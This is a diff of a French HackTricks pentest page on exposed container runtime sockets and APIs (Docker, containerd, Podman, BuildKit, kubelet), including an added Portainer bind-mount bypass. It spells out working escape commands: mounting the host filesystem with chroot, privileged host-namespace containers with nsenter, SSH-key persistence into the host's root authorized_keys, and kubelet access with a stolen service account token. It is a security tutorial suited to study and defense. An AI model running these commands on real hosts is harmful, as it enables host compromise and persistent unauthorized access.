@@ -1,22 +1,22 @@
-# Exposition de l’API du runtime et du daemon
+# <span class="translation-source-anchor" id="runtime-api-and-daemon-exposure"></span>Exposition de l’API d’exécution et des démons
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Vue d’ensemble
+## <span class="translation-source-anchor" id="overview"></span>Présentation
 
-De nombreuses compromissions réelles de conteneurs ne commencent pas du tout par une évasion de namespace. Elles commencent par un accès au plan de contrôle du runtime. Si une charge de travail peut communiquer avec `dockerd`, `containerd`, CRI-O, Podman ou kubelet via un socket Unix monté ou un listener TCP exposé, l’attaquant peut être en mesure de demander la création d’un nouveau conteneur avec davantage de privilèges, de monter le système de fichiers de l’hôte, de rejoindre les namespaces de l’hôte ou de récupérer des informations sensibles sur le nœud. Dans ces cas, l’API du runtime constitue la véritable frontière de sécurité, et sa compromission revient pratiquement à compromettre l’hôte.
+De nombreuses compromissions réelles de conteneurs ne commencent pas du tout par une évasion d’espace de noms. Elles commencent par un accès au plan de contrôle de l’environnement d’exécution. Si une charge de travail peut communiquer avec `dockerd`, `containerd`, CRI-O, Podman ou kubelet via un socket Unix monté ou un écouteur TCP exposé, l’attaquant peut être en mesure de demander un nouveau conteneur doté de privilèges supérieurs, de monter le système de fichiers de l’hôte, de rejoindre les espaces de noms de l’hôte ou de récupérer des informations sensibles sur le nœud. Dans ces cas, l’API d’exécution constitue la véritable frontière de sécurité, et sa compromission équivaut pratiquement à compromettre l’hôte.
 
-C’est pourquoi l’exposition du socket du runtime doit être documentée séparément des protections du kernel. Un conteneur doté de seccomp, de capabilities et d’un confinement MAC ordinaires peut tout de même se trouver à un appel API de la compromission de l’hôte si `/var/run/docker.sock` ou `/run/containerd/containerd.sock` est monté à l’intérieur. L’isolation kernel du conteneur actuel peut fonctionner exactement comme prévu, tandis que le plan de gestion du runtime reste entièrement exposé.
+C’est pourquoi l’exposition des sockets d’exécution doit être documentée séparément des protections du noyau. Un conteneur bénéficiant d’un profil seccomp ordinaire, de capacités et d’un confinement MAC peut tout de même n’être qu’à un appel d’API d’une compromission de l’hôte si `/var/run/docker.sock` ou `/run/containerd/containerd.sock` est monté à l’intérieur. L’isolation du noyau du conteneur actuel peut fonctionner exactement comme prévu, tandis que le plan de gestion de l’environnement d’exécution reste entièrement exposé.
 
-## Modèles d’accès au daemon
+## <span class="translation-source-anchor" id="daemon-access-models"></span>Modèles d’accès aux démons
 
-Docker Engine expose traditionnellement son API privilégiée via le socket Unix local `unix:///var/run/docker.sock`. Historiquement, il a également été exposé à distance via des listeners TCP tels que `tcp://0.0.0.0:2375` ou un listener protégé par TLS sur `2376`. Exposer le daemon à distance sans TLS robuste ni authentification du client revient à transformer l’API Docker en interface root distante.
+Docker Engine expose traditionnellement son API privilégiée via le socket Unix local `unix:///var/run/docker.sock`. Historiquement, elle a également été exposée à distance par des écouteurs TCP tels que `tcp://0.0.0.0:2375` ou un écouteur protégé par TLS sur le port `2376`. Exposer le démon à distance sans TLS robuste ni authentification des clients revient à transformer l’API Docker en une interface root à distance.
 
-containerd, CRI-O, Podman et kubelet exposent des surfaces similaires à fort impact. Les noms et les workflows diffèrent, mais pas le principe. Si l’interface permet à l’appelant de créer des charges de travail, de monter des chemins de l’hôte, de récupérer des identifiants ou de modifier des conteneurs en cours d’exécution, elle constitue un canal de gestion privilégié et doit être traitée comme tel.
+containerd, CRI-O, Podman et kubelet exposent des surfaces similaires à fort impact. Les noms et les procédures diffèrent, mais pas la logique. Si l’interface permet à l’appelant de créer des charges de travail, de monter des chemins de l’hôte, de récupérer des identifiants ou de modifier des conteneurs en cours d’exécution, il s’agit d’un canal de gestion privilégié qui doit être traité comme tel.
 
-Une interface web de gestion des conteneurs peut exposer la même frontière sans donner au compte local un accès direct au socket. Par exemple, [l’issue #493 de Portainer](https://github.com/portainer/portainer/issues/493) documentait une réinitialisation non authentifiée du mot de passe administrateur dans une ancienne version 1.11.1. Considérez une interface accessible localement uniquement comme une piste à vérifier : confirmez la version installée et le comportement d’authentification, le contrôle réel de l’administrateur, et si son endpoint géré peut créer des conteneurs avec un bind mount de l’hôte inscriptible. [La documentation de Portainer](https://docs.portainer.io/admin/environments/add/docker/socket) indique que la gestion via socket nécessite un accès au socket Docker ; un endpoint rootless ou restreint modifie l’impact sur l’hôte. Ne déduisez pas l’existence d’une faille d’authentification ou d’un accès root à l’hôte à partir du seul nom d’un processus, d’un port ou d’une chaîne de version.
+Une interface Web de gestion des conteneurs peut exposer la même frontière sans accorder au compte local un accès direct au socket. Par exemple, [le problème Portainer nº 493](https://github.com/portainer/portainer/issues/493) documentait une réinitialisation non authentifiée du mot de passe administrateur dans une ancienne version 1.11.1. Considérez une interface utilisateur accessible localement uniquement comme une piste à examiner : vérifiez la version installée et le comportement d’authentification, le contrôle réel de l’administrateur et la possibilité pour son point de terminaison géré de créer des conteneurs avec un montage lié inscriptible de l’hôte. [La documentation de Portainer](https://docs.portainer.io/admin/environments/add/docker/socket) précise que la gestion reposant sur un socket nécessite l’accès au socket Docker ; un point de terminaison sans privilèges root ou soumis à des restrictions réduit l’impact sur l’hôte. Ne déduisez pas l’existence d’une faille d’authentification ni d’un accès root à l’hôte à partir du seul nom d’un processus, d’un port ou d’une chaîne de version.
 
-Voici les chemins locaux courants à vérifier :
+Voici des chemins locaux courants à vérifier :
 
 ```text
 /var/run/docker.sock
@@ -29,24 +29,38 @@ Voici les chemins locaux courants à vérifier :
 /run/firecracker-containerd.sock
 ```
 
-Les stacks plus anciennes ou plus spécialisées peuvent également exposer des endpoints tels que `dockershim.sock`, `frakti.sock` ou `rktlet.sock`. Ils sont moins courants dans les environnements modernes, mais doivent être traités avec la même prudence lorsqu’on les rencontre, car ils constituent des surfaces de contrôle du runtime et non de simples sockets d’application.
+Les piles plus anciennes ou plus spécialisées peuvent également exposer des points de terminaison tels que `dockershim.sock`, `frakti.sock` ou `rktlet.sock`. Ils sont moins courants dans les environnements modernes, mais doivent être traités avec la même prudence lorsqu’on les rencontre, car ils représentent des surfaces de contrôle de l’environnement d’exécution plutôt que de simples sockets d’application.
 
-## Accès distant sécurisé
+### <span class="translation-source-anchor" id="validate-equivalent-docker-api-mount-forms-at-the-management-proxy"></span>Validez les formes équivalentes de montage de l’API Docker au niveau du proxy de gestion
 
-Si un daemon doit être exposé au-delà du socket local, la connexion doit être protégée par TLS et, de préférence, par une authentification mutuelle afin que le daemon vérifie le client et que le client vérifie le daemon. L’ancienne habitude d’ouvrir le daemon Docker en HTTP non chiffré par commodité est l’une des erreurs les plus dangereuses en administration de conteneurs, car la surface de l’API permet de créer directement des conteneurs privilégiés.
+Une interface de gestion peut autoriser la création de conteneurs tout en interdisant les montages de répertoires de l’hôte. Les chaînes `HostConfig.Binds` comme les objets `HostConfig.Mounts` peuvent demander des montages de répertoires via l’API Docker. Un proxy de Portainer pour la création de conteneurs vérifiait `Binds`, mais ne prenait pas en compte les entrées `Mounts` avec `Type: "bind"`. Un utilisateur authentifié non administrateur disposant des droits de création de conteneurs pouvait utiliser le champ alternatif malgré la restriction sur les montages de répertoires.<sup>[[3]](#references)[[4]](#references)</sup> Le fragment pertinent du corps de la requête est :<sup>[[3]](#references)</sup>
 
-La configuration Docker utilisée historiquement ressemblait à ceci :
+```json
+{
+  "HostConfig": {
+    "Mounts": [{"Type": "bind", "Source": "/host/path", "Target": "/mnt/host"}]
+  }
+}
+```
+
+Si le proxy concerné accepte la requête, le démon monte la source avec ses propres privilèges ; un montage en lecture-écriture peut exposer les fichiers de l’hôte au conteneur. Il s’agit d’une faille d’autorisation du proxy, et non d’un accès non authentifié au démon Docker. Testez les deux formes d’API lors de l’évaluation de la restriction du proxy sur les montages de répertoires.<sup>[[3]](#references)</sup>
+
+## <span class="translation-source-anchor" id="secure-remote-access"></span>Accès distant sécurisé
+
+Si un démon doit être exposé au-delà du socket local, la connexion doit être protégée par TLS et, de préférence, par une authentification mutuelle afin que le démon vérifie le client et que le client vérifie le démon. L’ancienne pratique consistant à exposer le démon Docker en HTTP non chiffré par commodité est l’une des erreurs les plus dangereuses en administration de conteneurs, car la surface d’API permet de créer directement des conteneurs privilégiés.
+
+La configuration Docker historique ressemblait à ceci :
 
 ```bash
 DOCKER_OPTS="-H unix:///var/run/docker.sock -H tcp://192.168.56.101:2376"
 sudo service docker restart
 ```
 
-Sur les hôtes basés sur systemd, la communication avec le daemon peut aussi apparaître sous la forme `fd://` : le processus hérite alors d’un socket déjà ouvert par systemd au lieu de le lier directement lui-même. L’essentiel n’est pas la syntaxe exacte, mais la conséquence sur la sécurité. Dès que le daemon écoute au-delà d’un socket local aux permissions strictes, la sécurité du transport et l’authentification des clients deviennent obligatoires, et non plus de simples mesures de renforcement facultatives.
+Sur les hôtes utilisant systemd, la communication avec le démon peut aussi apparaître sous la forme `fd://`, ce qui signifie que le processus hérite d’un socket déjà ouvert par systemd au lieu de l’ouvrir lui-même. La leçon essentielle ne porte pas sur la syntaxe exacte, mais sur les conséquences en matière de sécurité. Dès que le démon écoute au-delà d’un socket local dont les permissions sont strictement contrôlées, la sécurité du transport et l’authentification du client deviennent obligatoires, et non plus de simples mesures de renforcement facultatives.
 
-## Abus
+## <span class="translation-source-anchor" id="abuse"></span>Exploitation
 
-Si un socket de runtime est présent, vérifiez de quel socket il s’agit, s’il existe un client compatible et si un accès HTTP brut ou gRPC est possible :
+Si un socket d’exécution est présent, vérifiez de quel socket il s’agit, s’il existe un client compatible et si un accès HTTP brut ou gRPC est possible :
 
 ```bash
 find / -maxdepth 3 \( -name docker.sock -o -name containerd.sock -o -name crio.sock -o -name podman.sock -o -name kubelet.sock \) 2>/dev/null
@@ -60,11 +74,11 @@ crictl --runtime-endpoint unix:///var/run/crio/crio.sock ps 2>/dev/null
 buildctl --addr unix:///run/buildkit/buildkitd.sock debug workers 2>/dev/null
 ```
 
-Ces commandes sont utiles, car elles permettent de distinguer un chemin inexistant, un socket monté mais inaccessible et une API privilégiée active. Si le client fonctionne, la question suivante est de savoir si l’API peut lancer un nouveau conteneur avec un bind mount de l’hôte ou le partage de namespaces de l’hôte.
+Ces commandes sont utiles, car elles permettent de distinguer un chemin inexistant, un socket monté mais inaccessible et une API privilégiée opérationnelle. Si le client fonctionne, il faut ensuite déterminer si l’API peut lancer un nouveau conteneur avec un montage de répertoire de l’hôte ou le partage de son espace de noms.
 
-### Lorsqu’aucun client n’est installé
+### <span class="translation-source-anchor" id="when-no-client-is-installed"></span>Quand aucun client n’est installé
 
-L’absence de `docker`, de `podman` ou d’un autre CLI convivial ne signifie pas que le socket est sûr. Docker Engine communique en HTTP via son socket Unix, et Podman expose à la fois une API compatible avec Docker et une API native Libpod via `podman system service`. Ainsi, un environnement minimal disposant uniquement de `curl` peut suffire à piloter le daemon :
+L’absence de `docker`, de `podman` ou d’un autre outil en ligne de commande convivial ne signifie pas que le socket est sûr. Docker Engine utilise HTTP sur son socket Unix, et Podman expose à la fois une API compatible avec Docker et une API native Libpod via `podman system service`. Cela signifie qu’un environnement minimal ne disposant que de `curl` peut tout de même suffire à piloter le démon :
 
 ```bash
 curl --unix-socket /var/run/docker.sock http://localhost/_ping
@@ -78,35 +92,35 @@ curl --unix-socket /run/podman/podman.sock http://d/_ping
 curl --unix-socket /run/podman/podman.sock http://d/v1.40.0/images/json
 ```
 
-Pour l’exécution de code PHP limitée par `open_basedir`, [les connexions aux sockets Unix restent une voie distincte](../../../network-services-pentesting/pentesting-web/php-tricks-esp/php-useful-functions-disable_functions-open_basedir-bypass/#unix-sockets-outside-open_basedir) lorsque le processus PHP a l’autorisation système de s’y connecter.
+Pour l’exécution de code PHP limitée par `open_basedir`, [les connexions par socket Unix constituent une autre voie](../../../network-services-pentesting/pentesting-web/php-tricks-esp/php-useful-functions-disable_functions-open_basedir-bypass/#unix-sockets-outside-open_basedir) lorsque le processus PHP dispose des permissions système nécessaires pour s’y connecter.
 
-C’est important en post-exploitation, car les défenseurs suppriment parfois les binaires client habituels, mais laissent le socket de gestion monté. Sur les hôtes Podman, rappelez-vous que le chemin à forte valeur diffère selon que le déploiement est rootful ou rootless : `unix:///run/podman/podman.sock` pour les instances de service rootful et `unix://$XDG_RUNTIME_DIR/podman/podman.sock` pour celles rootless.
+C’est important lors d’une post-exploitation, car les défenseurs suppriment parfois les binaires clients habituels tout en laissant le socket de gestion monté. Sur les hôtes Podman, gardez à l’esprit que le chemin intéressant diffère selon que le déploiement est rootful ou rootless : `unix:///run/podman/podman.sock` pour les instances de service rootful et `unix://$XDG_RUNTIME_DIR/podman/podman.sock` pour celles en mode rootless.
 
-### Exemple complet : du socket Docker à root sur l’hôte
+### <span class="translation-source-anchor" id="full-example-docker-socket-to-host-root"></span>Exemple complet : du socket Docker à l’accès root sur l’hôte
 
-Si `docker.sock` est accessible, l’évasion classique consiste à démarrer un nouveau conteneur qui monte le système de fichiers racine de l’hôte, puis à exécuter `chroot` dedans :
+Si `docker.sock` est accessible, l’évasion classique consiste à démarrer un nouveau conteneur qui monte le système de fichiers racine de l’hôte, puis à y effectuer un `chroot` :
 
 ```bash
 docker -H unix:///var/run/docker.sock images
 docker -H unix:///var/run/docker.sock run --rm -it -v /:/host ubuntu:24.04 chroot /host /bin/bash
 ```
 
-Cela permet une exécution directe avec les privilèges root de l’hôte via le daemon Docker. L’impact ne se limite pas à la lecture de fichiers. Une fois dans le nouveau conteneur, l’attaquant peut modifier des fichiers de l’hôte, récupérer des identifiants, implanter une persistance ou démarrer d’autres workloads privilégiés.
+Cela permet d’exécuter directement des commandes avec les privilèges root sur l’hôte via le démon Docker. L’impact ne se limite pas à la lecture de fichiers. Une fois dans le nouveau conteneur, l’attaquant peut modifier des fichiers de l’hôte, récupérer des identifiants, installer un mécanisme de persistance ou démarrer d’autres charges de travail privilégiées.
 
-### Exemple complet : du socket Docker aux namespaces de l’hôte
+### <span class="translation-source-anchor" id="full-example-docker-socket-to-host-namespaces"></span>Exemple complet : du socket Docker aux espaces de noms de l’hôte
 
-Si l’attaquant préfère entrer dans les namespaces plutôt que de se limiter à l’accès au système de fichiers :
+Si l’attaquant préfère rejoindre les espaces de noms plutôt que de se limiter à l’accès au système de fichiers :
 
 ```bash
 docker -H unix:///var/run/docker.sock run --rm -it --pid=host --privileged ubuntu:24.04 bash
 nsenter --target 1 --mount --uts --ipc --net --pid -- bash
 ```
 
-Cette voie atteint l’hôte en demandant au runtime de créer un nouveau conteneur avec une exposition explicite des namespaces de l’hôte, plutôt qu’en exploitant le conteneur actuel.
+Cette méthode permet d’accéder à l’hôte en demandant au moteur d’exécution de créer un nouveau conteneur exposant explicitement les espaces de noms de l’hôte, plutôt qu’en exploitant le conteneur existant.
 
-### Schéma de persistance via socket Docker
+### <span class="translation-source-anchor" id="docker-socket-persistence-pattern"></span>Schéma de persistance via le socket Docker
 
-Le contrôle du runtime peut aussi servir à assurer la persistance, au lieu d’obtenir un shell ponctuel. Le schéma général consiste à créer un conteneur auxiliaire avec un montage de l’hôte, à écrire des éléments d’accès autorisés ou un hook de démarrage dans le système de fichiers de l’hôte monté, puis à vérifier que l’hôte les prend en compte.
+Le contrôle du moteur d’exécution peut également servir à établir une persistance plutôt qu’à lancer un shell ponctuel. Le schéma général consiste à créer un conteneur auxiliaire avec un montage de l’hôte, à écrire des éléments d’accès autorisés ou un script de démarrage dans le système de fichiers monté de l’hôte, puis à vérifier que l’hôte les prend en compte.
 
 Exemple de structure :
 
@@ -117,11 +131,11 @@ docker -H unix:///var/run/docker.sock cp ./id_ed25519.pub helper:/tmp/key.pub
 docker -H unix:///var/run/docker.sock exec helper sh -c 'cat /tmp/key.pub >>/host/root/.ssh/authorized_keys'
 ```
 
-La même idée peut cibler des unités systemd, des fragments cron, des fichiers de démarrage d’applications ou des clés SSH, selon ce que l’opérateur veut démontrer. Le point important est que la modification persistante est effectuée grâce aux privilèges du daemon d’exécution sur le système de fichiers de l’hôte, et non grâce à des privilèges supplémentaires dans le conteneur d’origine.
+La même méthode peut cibler des unités systemd, des fragments cron, des fichiers de démarrage d’applications ou des clés SSH, selon ce que l’opérateur souhaite démontrer. L’important est que la modification persistante passe par les droits du démon du moteur d’exécution sur le système de fichiers de l’hôte, et non par des privilèges supplémentaires dans le conteneur d’origine.
 
-### Raw Docker API Helper Pivot
+### <span class="translation-source-anchor" id="raw-docker-api-helper-pivot"></span>Pivot via l’API Docker brute
 
-Lorsque la CLI Docker est absente, le même flux de travail avec montage de l’hôte peut être exécuté via HTTP sur le socket Unix. Le flux générique consiste à confirmer l’API, créer un conteneur d’assistance avec un montage bind de l’hôte, le démarrer, créer une instance exec, puis démarrer cette instance exec.
+Lorsque l’interface en ligne de commande Docker est absente, le même processus de création d’un conteneur auxiliaire avec montage de l’hôte peut être piloté par HTTP via le socket Unix. Le processus général consiste à vérifier l’API, créer un conteneur auxiliaire avec un montage bind de l’hôte, le démarrer, créer une instance exec, puis démarrer cette instance.
 
 ```bash
 curl --unix-socket /var/run/docker.sock http://localhost/_ping
@@ -136,9 +150,9 @@ curl --unix-socket /var/run/docker.sock \
   -X POST http://localhost/v1.54/containers/helper/exec
 ```
 
-La requête finale `/exec/<id>/start` dépend de l’ID exec renvoyé, mais le point de sécurité ne dépend pas des détails exacts du JSON : un accès direct à l’API d’un daemon Docker rootful suffit pour demander une charge de travail auxiliaire plus puissante.
+La requête finale `/exec/<id>/start` dépend de l’ID exec renvoyé, mais le principe de sécurité ne dépend pas de la structure JSON exacte : un accès brut à l’API d’un démon Docker exécuté avec les privilèges root suffit pour demander une charge de travail auxiliaire plus puissante.
 
-### Exemple complet : socket containerd
+### <span class="translation-source-anchor" id="full-example-containerd-socket"></span>Exemple complet : socket containerd
 
 Un socket `containerd` monté est généralement tout aussi dangereux :<sup>[[1]](#references)</sup>
 
@@ -148,7 +162,7 @@ ctr --address /run/containerd/containerd.sock run --tty --privileged --mount typ
 chroot /host /bin/sh
 ```
 
-Si un client davantage de type Docker est présent, `nerdctl` peut être plus pratique que `ctr`, car il expose des options familières telles que `--privileged`, `--pid=host` et `-v` :
+Si un client plus proche de Docker est présent, `nerdctl` peut être plus pratique que `ctr`, car il propose des options familières comme `--privileged`, `--pid=host` et `-v` :
 
 ```bash
 nerdctl --address /run/containerd/containerd.sock --namespace k8s.io run --rm -it \
@@ -156,20 +170,20 @@ nerdctl --address /run/containerd/containerd.sock --namespace k8s.io run --rm -i
 chroot /host /bin/sh
 ```
 
-L’impact reste une compromission de l’hôte. Même si les outils spécifiques à Docker sont absents, une autre API de runtime peut offrir le même pouvoir administratif. Sur les nœuds Kubernetes, `crictl` peut également suffire pour la reconnaissance et l’interaction avec les conteneurs, car il communique directement avec le endpoint CRI.
+L’impact est là encore la compromission de l’hôte. Même en l’absence d’outils spécifiques à Docker, une autre API de moteur d’exécution peut offrir les mêmes pouvoirs d’administration. Sur les nœuds Kubernetes, `crictl` peut également suffire à la reconnaissance et à l’interaction avec les conteneurs, car il communique directement avec le point de terminaison CRI.
 
-### BuildKit Socket
+### <span class="translation-source-anchor" id="buildkit-socket"></span>Socket BuildKit
 
-`buildkitd` est facile à négliger, car on le considère souvent comme « juste le backend de build », mais le daemon reste un plan de contrôle privilégié. Un `buildkitd.sock` accessible peut permettre à un attaquant d’exécuter des étapes de build arbitraires, d’inspecter les capacités des workers, d’utiliser des contextes locaux depuis l’environnement compromis et de demander des entitlements dangereux tels que `network.host` ou `security.insecure` lorsque le daemon est configuré pour les autoriser.
+`buildkitd` passe facilement inaperçu, car on le considère souvent comme « simplement le moteur de compilation », mais le démon reste un plan de contrôle privilégié. Un socket `buildkitd.sock` accessible peut permettre à un attaquant d’exécuter des étapes de compilation arbitraires, d’inspecter les capacités des nœuds de travail, d’utiliser des contextes locaux de l’environnement compromis, et de demander des autorisations dangereuses telles que `network.host` ou `security.insecure`, si la configuration du démon les autorise.
 
-Les premières interactions utiles sont les suivantes :
+Voici des premières interactions utiles :
 
 ```bash
 buildctl --addr unix:///run/buildkit/buildkitd.sock debug workers
 buildctl --addr unix:///run/buildkit/buildkitd.sock du
 ```
 
-Si le daemon accepte des requêtes de build, vérifiez si des entitlements non sécurisés sont disponibles :
+Si le démon accepte les requêtes de compilation, vérifiez si des autorisations non sécurisées sont disponibles :
 
 ```bash
 buildctl --addr unix:///run/buildkit/buildkitd.sock build \
@@ -181,13 +195,13 @@ buildctl --addr unix:///run/buildkit/buildkitd.sock build \
   --output type=local,dest=/tmp/buildkit-out
 ```
 
-L’impact exact dépend de la configuration du daemon, mais un service BuildKit rootful avec des entitlements permissifs n’est pas une simple commodité sans risque pour les développeurs. Considérez-le comme une autre surface administrative de grande valeur, en particulier sur les runners CI et les nœuds de build partagés.
+L’impact exact dépend de la configuration du démon, mais un service BuildKit exécuté avec les privilèges root et des autorisations permissives n’est pas une simple commodité anodine pour les développeurs. Considérez-le comme une autre surface d’administration de grande valeur, en particulier sur les exécuteurs CI et les nœuds de compilation partagés.
 
-### API du kubelet sur TCP
+### <span class="translation-source-anchor" id="kubelet-api-over-tcp"></span>API Kubelet sur TCP
 
-Le kubelet n’est pas un runtime de conteneurs, mais il fait toujours partie du plan de gestion du nœud et entre souvent dans la même discussion sur les limites de confiance. Si le port sécurisé `10250` du kubelet est accessible depuis le workload, ou si des identifiants de nœud, des kubeconfigs ou des droits de proxy sont exposés, l’attaquant peut être en mesure d’énumérer les Pods, de récupérer des logs ou d’exécuter des commandes dans des conteneurs locaux au nœud sans jamais passer par le chemin d’admission du serveur API Kubernetes.
+Le kubelet n’est pas un moteur d’exécution de conteneurs, mais il fait tout de même partie du plan de gestion des nœuds et entre souvent dans la réflexion sur les limites de confiance. Si le port sécurisé du kubelet `10250` est accessible depuis la charge de travail, ou si des identifiants de nœud, des kubeconfigs ou des droits de proxy sont exposés, l’attaquant peut énumérer les Pods, récupérer les journaux, ou exécuter des commandes dans des conteneurs locaux au nœud sans jamais passer par le chemin d’admission du serveur d’API Kubernetes.
 
-Commencez par une découverte rapide :
+Commencez par une reconnaissance peu coûteuse :
 
 ```bash
 curl -sk https://127.0.0.1:10250/pods
@@ -196,11 +210,11 @@ TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null)
 curl -sk -H "Authorization: Bearer $TOKEN" https://127.0.0.1:10250/pods
 ```
 
-Si le chemin proxy du kubelet ou de l’API server autorise `exec`, un client compatible WebSocket peut ainsi exécuter du code dans d’autres conteneurs du nœud. C’est aussi pourquoi l’autorisation `nodes/proxy` avec seulement la permission `get` est plus dangereuse qu’il n’y paraît : la requête peut tout de même atteindre des endpoints du kubelet qui exécutent des commandes, et ces interactions directes avec le kubelet n’apparaissent pas dans les journaux d’audit Kubernetes normaux.<sup>[[2]](#references)</sup>
+Si le kubelet ou le chemin proxy du serveur d’API autorise `exec`, un client compatible avec WebSocket peut permettre l’exécution de code dans d’autres conteneurs du nœud. C’est aussi pourquoi `nodes/proxy` avec uniquement l’autorisation `get` est plus dangereux qu’il n’y paraît : la requête peut tout de même atteindre des points de terminaison du kubelet qui exécutent des commandes, et ces interactions directes avec le kubelet n’apparaissent pas dans les journaux d’audit Kubernetes habituels.<sup>[[2]](#references)</sup>
 
-## Vérifications
+## <span class="translation-source-anchor" id="checks"></span>Vérifications
 
-L’objectif de ces vérifications est de déterminer si le conteneur peut atteindre un plan de gestion qui aurait dû rester hors de la frontière de confiance.
+L’objectif de ces vérifications est de déterminer si le conteneur peut accéder à un plan de gestion qui aurait dû rester en dehors de la limite de confiance.
 
 ```bash
 mount | grep -E '/var/run|/run|docker.sock|containerd.sock|crio.sock|podman.sock|kubelet.sock'
@@ -209,26 +223,27 @@ env | grep -E 'DOCKER_HOST|CONTAINERD_ADDRESS|CRI_CONFIG_FILE|BUILDKIT_HOST|XDG_
 find /run /var/run -maxdepth 3 \( -name 'buildkitd.sock' -o -name 'podman.sock' \) 2>/dev/null
 ```
 
-Ce qui est intéressant ici :
+Voici les éléments intéressants :
 
-- Un socket runtime monté constitue généralement un accès administratif direct plutôt qu’une simple divulgation d’informations.
-- Un listener TCP sur le port `2375` sans TLS doit être considéré comme une condition de compromission à distance.
-- Les variables d’environnement telles que `DOCKER_HOST` révèlent souvent que la charge de travail a été conçue intentionnellement pour communiquer avec le runtime de l’hôte.
+- Un socket d’exécution monté constitue généralement un accès administratif direct plutôt qu’une simple divulgation d’informations.
+- Un port TCP à l’écoute sur `2375` sans TLS doit être considéré comme une situation de compromission à distance.
+- Des variables d’environnement telles que `DOCKER_HOST` révèlent souvent que la charge de travail a été conçue intentionnellement pour communiquer avec le moteur d’exécution de l’hôte.
 
-## Valeurs par défaut du runtime
+## <span class="translation-source-anchor" id="runtime-defaults"></span>Valeurs par défaut des runtimes
 
 | Runtime / plateforme | État par défaut | Comportement par défaut | Affaiblissement manuel courant |
 | --- | --- | --- | --- |
-| Docker Engine | Socket Unix local par défaut | `dockerd` écoute sur le socket local et le daemon s’exécute généralement avec les privilèges root | Montage de `/var/run/docker.sock`, exposition de `tcp://...:2375`, TLS faible ou absent sur `2376` |
-| Podman | CLI sans daemon par défaut | Aucun daemon privilégié à longue durée de vie n’est nécessaire pour une utilisation locale ordinaire ; les sockets API peuvent toutefois être exposés lorsque `podman system service` est activé | Exposition de `podman.sock`, exécution du service sur toutes les interfaces, utilisation de l’API avec les privilèges root |
-| containerd | Socket local privilégié | API administrative exposée via le socket local et généralement utilisée par des outils de niveau supérieur | Montage de `containerd.sock`, accès étendu à `ctr` ou `nerdctl`, exposition d’espaces de noms privilégiés |
-| CRI-O | Socket local privilégié | Le point de terminaison CRI est destiné aux composants de confiance locaux au nœud | Montage de `crio.sock`, exposition du point de terminaison CRI à des charges de travail non fiables |
-| Kubernetes kubelet | API de gestion locale au nœud | Le kubelet ne devrait pas être largement accessible depuis les Pods ; selon l’authn/authz, l’accès peut exposer l’état des Pods, des identifiants et des fonctionnalités d’exécution | Montage de sockets ou de certificats kubelet, auth kubelet faible, réseau de l’hôte avec point de terminaison kubelet accessible |
+| Moteur Docker | Socket Unix local par défaut | `dockerd` écoute sur le socket local et le démon fonctionne généralement avec les privilèges root | montage de `/var/run/docker.sock`, exposition de `tcp://...:2375`, TLS faible ou absent sur `2376` |
+| Podman | Interface en ligne de commande sans démon par défaut | Aucun démon privilégié persistant n’est requis pour une utilisation locale ordinaire ; des sockets API peuvent néanmoins être exposés lorsque `podman system service` est activé | exposition de `podman.sock`, exécution du service à grande échelle, utilisation de l’API en mode root |
+| containerd | Socket local privilégié | API d’administration exposée via le socket local et généralement utilisée par des outils de niveau supérieur | montage de `containerd.sock`, accès étendu à `ctr` ou `nerdctl`, exposition d’espaces de noms privilégiés |
+| CRI-O | Socket local privilégié | Le point de terminaison CRI est destiné aux composants de confiance locaux au nœud | montage de `crio.sock`, exposition du point de terminaison CRI à des charges de travail non fiables |
+| kubelet Kubernetes | API de gestion locale au nœud | Le kubelet ne doit pas être largement accessible depuis les Pods ; l’accès peut exposer l’état des pods, les identifiants et les fonctionnalités d’exécution, selon l’authentification et l’autorisation | montage de sockets ou de certificats kubelet, authentification kubelet faible, réseau de l’hôte associé à un point de terminaison kubelet accessible |
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>Références
 
 - [1] [Exploitation du socket containerd, partie 1](https://thegreycorner.com/2025/02/12/containerd-socket-exploitation-part-1.html)
-- [2] [Risques de contournement de l’API Server Kubernetes](https://kubernetes.io/docs/concepts/security/api-server-bypass-risks/)
-{{#include ../../../banners/hacktricks-training.md}}
+- [2] [Risques de contournement du serveur d’API Kubernetes](https://kubernetes.io/docs/concepts/security/api-server-bypass-risks/)
+- [3] [Avis de sécurité Portainer - Contournement de la restriction des montages liés via HostConfig.Mounts](https://github.com/portainer/portainer/security/advisories/GHSA-7fw3-x4r2-g7wc)
+- [4] [Securelist - Sécurité de la virtualisation : cas de rançongiciels ciblant ESXi et Proxmox](https://securelist.com/virtualization-security-esxi-and-proxmox-ransomware-cases/121819)
